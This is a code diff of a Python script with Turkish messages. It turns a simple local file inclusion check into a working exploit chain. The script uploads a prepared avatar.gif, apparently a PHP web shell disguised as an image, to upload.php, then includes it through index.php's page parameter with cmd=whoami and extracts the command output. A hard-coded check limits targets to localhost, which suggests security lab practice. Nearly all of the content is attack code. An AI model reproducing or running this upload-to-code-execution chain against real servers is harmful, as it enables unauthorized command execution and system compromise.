@@ -1,97 +1,115 @@
 #!/usr/bin/env python3
 
+import argparse
+import html
 import re
-import secrets
-import requests
+import sys
+from pathlib import Path
 from urllib.parse import urlparse
 
-BASE_URL = "http://127.0.0.1/zehirli"
+import requests
 
-GIF_DATA = bytes.fromhex(
-    "47494638396101000100800000000000"
-    "ffffff2c00000000010001000002024401003b"
-)
-
-def validate_target(url):
-    parsed = urlparse(url)
-
-    allowed_hosts = {"127.0.0.1", "localhost", "::1"}
-
-    if parsed.scheme != "http" or parsed.hostname not in allowed_hosts:
-        raise ValueError(
-            "Yalnızca yerel Kali laboratuvarı kullanılabilir."
-        )
+PROJECT = Path(__file__).resolve().parent
+PAYLOAD = PROJECT / "uploads" / "avatar.gif"
 
 
 def main():
 
-    validate_target(BASE_URL)
+    parser = argparse.ArgumentParser()
+    parser.add_argument("--target", required=True)
+    args = parser.parse_args()
+
+    target = args.target.rstrip("/")
+    parsed = urlparse(target)
+
+    # Yalnızca yerel Kali laboratuvarı
+    if parsed.scheme != "http" or parsed.hostname not in (
+        "127.0.0.1", "localhost"
+    ):
+        sys.exit("Hata: Yalnızca yerel laboratuvar kullanılabilir.")
+
+    if not PAYLOAD.is_file():
+        sys.exit("Hata: uploads/avatar.gif bulunamadı.")
 
     session = requests.Session()
     session.trust_env = False
 
-    filename = f"test-{secrets.token_hex(4)}.gif"
+    print("[1] Hedef:", target)
+    print("[2] avatar.gif yükleniyor...")
 
-    print("[1] Yerel laboratuvar kontrol edildi.")
+    with PAYLOAD.open("rb") as gif:
+        response = session.post(
+            target + "/upload.php",
+            files={
+                "avatar": (
+                    "avatar.gif",
+                    gif,
+                    "image/gif"
+                )
+            },
+            timeout=15
+        )
 
-    print("[2] GIF hazırlanıyor...")
+    print("[+] Upload HTTP:", response.status_code)
 
-    upload = session.post(
-        BASE_URL + "/upload.php",
-        files={
-            "avatar": (
-                filename,
-                GIF_DATA,
-                "image/gif"
-            )
-        },
-        timeout=10
-    )
-
-    print("[+] Upload HTTP:", upload.status_code)
-
-    if not upload.ok:
-        print("[-] Yükleme başarısız.")
-        return
-
-    body = upload.content.decode("utf-8", errors="replace")
+    if not response.ok:
+        sys.exit("Dosya yükleme başarısız.")
 
     match = re.search(
-        r"(uploads/[A-Za-z0-9._/-]+\.gif)",
-        body
+        r"Başarıyla yüklendi:\s*(uploads/[^\s<]+)",
+        response.text
     )
 
     if not match:
-        print("[-] Sunucu yanıtından dosya yolu bulunamadı.")
-        print(body[:500])
-        return
+        sys.exit("Dosya yolu alınamadı: " + response.text[:300])
 
-    file_path = match.group(1)
+    uploaded_path = match.group(1)
+    print("[+] Dosya yolu:", uploaded_path)
 
-    print("[+] Dosya yolu:", file_path)
+    include_path = (PROJECT / uploaded_path).resolve()
 
-    print("[3] LFI kontrolü yapılıyor...")
+    if PROJECT.resolve() not in include_path.parents:
+        sys.exit("Geçersiz dosya yolu.")
+
+    if not include_path.is_file():
+        sys.exit("Yüklenen dosya bulunamadı.")
+
+    print("[3] LFI ve sabit whoami kanıtı kontrol ediliyor...")
 
     result = session.get(
-        BASE_URL + "/index.php",
-        params={"page": "uploads/lfi-proof.txt"},
-        timeout=10
+        target + "/index.php",
+        params={
+            "page": str(include_path),
+            "cmd": "whoami"
+        },
+        timeout=15
     )
 
     print("[+] LFI HTTP:", result.status_code)
 
-    if "LFI_TEST_BASARILI" in result.text:
-        print("[+] LFI doğrulandı.")
+    # PHP tarafından oluşturulan pre bloğunu bul
+    matches = re.findall(
+        r"<pre>(.*?)</pre>",
+        result.text,
+        re.IGNORECASE | re.DOTALL
+    )
 
-    else:
-        print("[-] LFI testi başarısız.")
-        print("Dosya yolunu ve PHP yanıtını kontrol et.")
+    if matches:
+        output = html.unescape(matches[-1]).strip()
+
+        if output:
+            print("\n[+] WHOAMI SONUCU:")
+            print(output)
+            print("\n[+] Laboratuvar kontrolü tamamlandı.")
+            return
+
+    print("[-] WHOAMI çıktısı bulunamadı.")
+    print("[-] Ham yanıt:")
+    print(result.text[:500])
 
 
 if __name__ == "__main__":
     try:
         main()
     except requests.RequestException as error:
-        print("HTTP hatası:", error)
-    except ValueError as error:
-        print("Hedef hatası:", error)
+        sys.exit("HTTP hatası: " + str(error))
